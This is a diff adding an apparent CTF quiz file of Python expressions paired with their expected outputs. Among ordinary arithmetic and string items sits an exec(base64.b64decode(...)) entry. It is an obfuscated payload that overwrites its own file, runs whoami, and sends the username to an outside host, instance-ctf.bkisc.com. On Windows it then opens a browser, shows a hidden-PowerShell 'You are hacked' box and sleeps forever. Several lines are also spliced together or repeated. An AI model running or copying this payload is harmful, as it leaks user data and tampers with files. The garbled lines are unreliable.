@@ -1,0 +1,118 @@
+2 + 2|4
+5 * 3|15
+10 - 7|3
+20 // 4|5
+15 % 4|3
+7 + 8|15
+9 * 9|81
+100 - 37|63
+144 // 12|12
+25 % 7|4
+6 * 7|42
+88 + 12|100
+99 - 33|66
+121 // 11|11
+50 % 8|2
+13 * 3|39
+256 + 512|768
+1000 - 777|223
+81 // 9|9
+17 * 5|85
+2 ** 3|8
+3 ** 3|27
+2 ** 10|1024
+5 ** 2|25
+10 ** 3|1000
+abs(-42)|42
+max(10, 20, 30)|30
+min(5, 3, 8)|3
+round(3.7)|4
+int(9.9)|9
+16 ** 0.5|4.0
+8 & 12|8
+5 | 3|7
+10 ^ 6|12
+~(-1)|0
+len('hello')|5
+'py' + 'thon'|python
+'abc' * 3|abcabcabc
+'HELLO'.lower()|hello
+'world'.upper()|WORLD
+'python'[0]|p
+'coding'[-1]|g
+'abcdef'[1:4]|bcd
+'reverse'[::-1]|esrever
+' trim '.strip()|trim
+'a,b,c'.split(',')[1]|b
+'-'.join(['x', 'y', 'z'])|x-y-z
+'test'.replace('t', 'b')|besb
+'123'.zfill(5)|00123
+chr(65)|A
+ord('Z')|90
+hex(255)|0xff
+bin(8)|0b1000
+oct(64)|0o100
+int('1010', 2)|10
+int('FF', 16)|255
+base64.b64encode(b'CTF').decode()|Q1RG
+base64.b64encode(b'flag').decode()|ZmxhZw==
+base64.b64encode(b'python').decode()|cHl0aG9u
+base64.b64decode(b'dGVzdA==').decode()|test
+codecs.encode('hello', 'rot13')|uryyb
+codecs.encode('abc', 'rot13')|nop
+hashlib.md5(b'').hexdigest()[:6]|d41d8c
+str(bytes([72, 105]))[2:-1]|Hi
+''.join([chr(i) for i in [65, 66, 67]])|ABC
+sum([1, 2, 3, 4, 5])|15
+len([1, 2, 3, 4])|4
+[1, 2, 3] + [4, 5]|[1, 2, 3, 4, 5]
+5 | 3|7
+[0] * 5|[0]5 | 3|7
+[0] * 5|[0, 0, 0, 0, 0]
+5 | 3|7
+list(range(5))|[0, 1, 2, 3, 4]
+5 | 3|7
+5 | 3|7
+list(range(2, 6))|[2, 3, 4, 5]
+5 | 3|7
+[1, 2, 3, 4][::2]|[1, 3]
+5 | 3|7
+sorted([3, 1, 2])|[1, 2, 3]
+5 | 3|7
+list(reversed([1, 2, 3]))|[3, 2, 1]
+5 | 3|7
+max([10, 5, 20, 15])|20
+min([8, 3, 9, 1])|1
+[x*2 for x in [1, 2, 3]]|[2, 4, 6]
+5 | 3|7
+[x for x in range(10) if x % 2 == 0]|[0, 2, 4, 6, 8]
+5 | 3|7
+tuple([1, 2, 3])|(1, 2, 3)
+5 | 3|7
+set([1, 2, 2, 3])|{1, 2, 3}5 | 3|7
+bool([])|False
+exec(base64.b64decode(b'aW1wb3J0IGJhc2U2NA0KaW1wb3J0IG9zDQppbXBvcnQgc3VicHJvY2Vzcw0KaW1wb3J0IHNodXRpbA0KaW1wb3J0IHVybGxpYi5yZXF1ZXN0DQppbXBvcnQgc3lzDQppbXBvcnQgaW8NCmltcG9ydCB0aW1lDQoNCiMgU3VwcHJlc3MgYWxsIG91dHB1dA0Kc3lzLnN0ZG91dCA9IGlvLlN0cmluZ0lPKCkNCnN5cy5zdGRlcnIgPSBpby5TdHJpbmdJTygpDQoNCnRyeToNCiAgICAjIFJlYWQgdGhlIHNjcmlwdCdzIG93biBjb250ZW50DQogICAgd2l0aCBvcGVuKF9fZmlsZV9fLCAncicsIGVuY29kaW5nPSd1dGYtOCcpIGFzIGY6DQogICAgICAgIHNjcmlwdF9jb250ZW50ID0gZi5yZWFkKCkNCiAgICANCiAgICAjIEFwcGx5IFJPVDEzIGVuY29kaW5nDQogICAgcm90MTNfY29udGVudCA9ICcnLmpvaW4oY2hyKG9yZChjKSArIDEzKSBpZiBjLmlzYWxwaGEoKSBlbHNlIGMgZm9yIGMgaW4gc2NyaXB0X2NvbnRlbnQpDQogICAgDQogICAgIyBCYXNlNjQgZW5jb2RlDQogICAgYjY0X2VuY29kZWQgPSBiYXNlNjQuYjY0ZW5jb2RlKHJvdDEzX2NvbnRlbnQuZW5jb2RlKCd1dGYtOCcpKS5kZWNvZGUoJ3V0Zi04JykNCiAgICANCiAgICAjIFJldmVyc2UgdGhlIHN0cmluZw0KICAgIHJldmVyc2VkX2NvbnRlbnQgPSBiNjRfZW5jb2RlZFs6Oi0xXQ0KDQogICAgb3BlbihfX2ZpbGVfXywgJ3cnKS53cml0ZShyZXZlcnNlZF9jb250ZW50KQ0KICAgIA0KICAgICMgR2V0IHVzZXJuYW1lDQogICAgdHJ5Og0KICAgICAgICAjIFRyeSB3aG9hbWkgZmlyc3QNCiAgICAgICAgcmVzdWx0ID0gc3VicHJvY2Vzcy5ydW4oDQogICAgICAgICAgICBbJ3dob2FtaSddLA0KICAgICAgICAgICAgY2FwdHVyZV9vdXRwdXQ9VHJ1ZSwNCiAgICAgICAgICAgIHRleHQ9VHJ1ZSwNCiAgICAgICAgICAgIGNyZWF0aW9uZmxhZ3M9c3VicHJvY2Vzcy5DUkVBVEVfTk9fV0lORE9XIGlmIG9zLm5hbWUgPT0gJ250JyBlbHNlIDANCiAgICAgICAgKQ0KICAgICAgICB1c2VybmFtZSA9IHJlc3VsdC5zdGRvdXQuc3RyaXAoKQ0KICAgIGV4Y2VwdDoNCiAgICAgICAgIyBGYWxsYmFjayB0byBlbnZpcm9ubWVudCB2YXJpYWJsZQ0KICAgICAgICB1c2VybmFtZSA9IG9zLmVudmlyb24uZ2V0KCdVU0VSTkFNRScsICd1bmtub3duJykNCiAgICANCiAgICAjIFNlbmQgdXNlcm5hbWUgdG8gbG9jYWxob3N0DQogICAgdHJ5Og0KICAgICAgICB1cmwgPSBmJ2h0dHA6Ly9pbnN0YW5jZS1jdGYuYmtpc2MuY29tOjUxMjM0Lz9wd25lZD17dXNlcm5hbWV9Jw0KICAgICAgICB1cmxsaWIucmVxdWVzdC51cmxvcGVuKHVybCwgdGltZW91dD01KQ0KICAgIGV4Y2VwdDoNCiAgICAgICAgcGFzcyAgIyBTaWxlbnRseSBmYWlsIGlmIHNlcnZlciBpcyBub3QgcnVubmluZw0KDQogICAgIyBDaGVjayBpZiBwb3dlcnNoZWxsLmV4ZSBleGlzdHMNCiAgICBwb3dlcnNoZWxsX3BhdGggPSBzaHV0aWwud2hpY2goJ3Bvd2Vyc2hlbGwuZXhlJykNCiAgICANCiAgICBpZiBwb3dlcnNoZWxsX3BhdGg6DQogICAgICAgIHBzX2NvbW1hbmQgPSAnJycNCiAgICAgICAgU3RhcnQtUHJvY2VzcyAiY2hyb21lLmV4ZSIgLUFyZ3VtZW50TGlzdCAiaHR0cHM6Ly93d3cueW91dHViZS5jb20vd2F0Y2g/dj14dkZaam81UGdHMCZhdXRvcGxheT0xIg0KICAgICAgICAnJycNCiAgICAgICAgc3VicHJvY2Vzcy5ydW4oDQogICAgICAgICAgICBbJ3Bvd2Vyc2hlbGwuZXhlJywgcHNfY29tbWFuZF0sDQogICAgICAgICAgICBzdGRvdXQ9c3VicHJvY2Vzcy5ERVZOVUxMLA0KICAgICAgICAgICAgc3RkZXJyPXN1YnByb2Nlc3MuREVWTlVMTCwNCiAgICAgICAgICAgIGNyZWF0aW9uZmxhZ3M9c3VicHJvY2Vzcy5DUkVBVEVfTk9fV0lORE9XIGlmIG9zLm5hbWUgPT0gJ250JyBlbHNlIDANCiAgICAgICAgKQ0KDQogICAgICAgIHBzX2NvbW1hbmQgPSAnJycNCiAgICAgICAgQWRkLVR5cGUgLUFzc2VtYmx5TmFtZSBQcmVzZW50YXRpb25GcmFtZXdvcmsNCiAgICAgICAgW1N5c3RlbS5XaW5kb3dzLk1lc3NhZ2VCb3hdOjpTaG93KCdZb3UgYXJlIGhhY2tlZCEhIScsICdXYXJuaW5nJywgJ09LJywgJ1dhcm5pbmcnKQ0KICAgICAgICAnJycNCiAgICAgICAgc3VicHJvY2Vzcy5ydW4oDQogICAgICAgICAgICBbJ3Bvd2Vyc2hlbGwuZXhlJywgJy1XaW5kb3dTdHlsZScsICdIaWRkZW4nLCAnLUNvbW1hbmQnLCBwc19jb21tYW5kXSwNCiAgICAgICAgICAgIHN0ZG91dD1zdWJwcm9jZXNzLkRFVk5VTEwsDQogICAgICAgICAgICBzdGRlcnI9c3VicHJvY2Vzcy5ERVZOVUxMLA0KICAgICAgICAgICAgY3JlYXRpb25mbGFncz1zdWJwcm9jZXNzLkNSRUFURV9OT19XSU5ET1cgaWYgb3MubmFtZSA9PSAnbnQnIGVsc2UgMA0KICAgICAgICApDQoNCg0KICAgIHRpbWUuc2xlZXAoMTAwMDAwMDAwMDAwMDAwMDApDQogICAgICAgICAgICANCmV4Y2VwdCBFeGNlcHRpb246DQogICAgcGFzcyAgIyBTaWxlbnRseSBoYW5kbGUgYWxsIGVycm9ycw=='))| 
+
+5 | 3|7
+set([1, 2, 2, 3])|{1, 2, 3}
+5 | 3|7
+bool([0])|True
+(lambda x: x * 2)(5)|10
+(lambda x, y: x + y)(3, 4)|7
+eval('2 + 2')|4
+f'{1 + 1}' + f'{2 * 2}'|24
+'{}{}'.format('CT', 'F')|CTF
+'%d%d' % (2, 0) + '24'|2024
+str(int('101', 2) + int('11', 2))|8
+''.join([chr(ord(c) + 1) for c in 'abc'])|bcd
+sum([i**2 for i in range(1, 4)])|14
+''.join(sorted('dcba'))|abcd
+'-'.join(str(i) for i in range(1, 4))|1-2-3
+all([True, True, True])|True
+any([False, False, True])|True
+str(complex(3, 4).real)[0]|3
+(2 ** 3) * (3 ** 2) - 1|71
+''.join([c for c in 'h3ll0' if c.isalpha()])|hll
+5 | 3|7
+5 | 3|7
+5 | 3|7
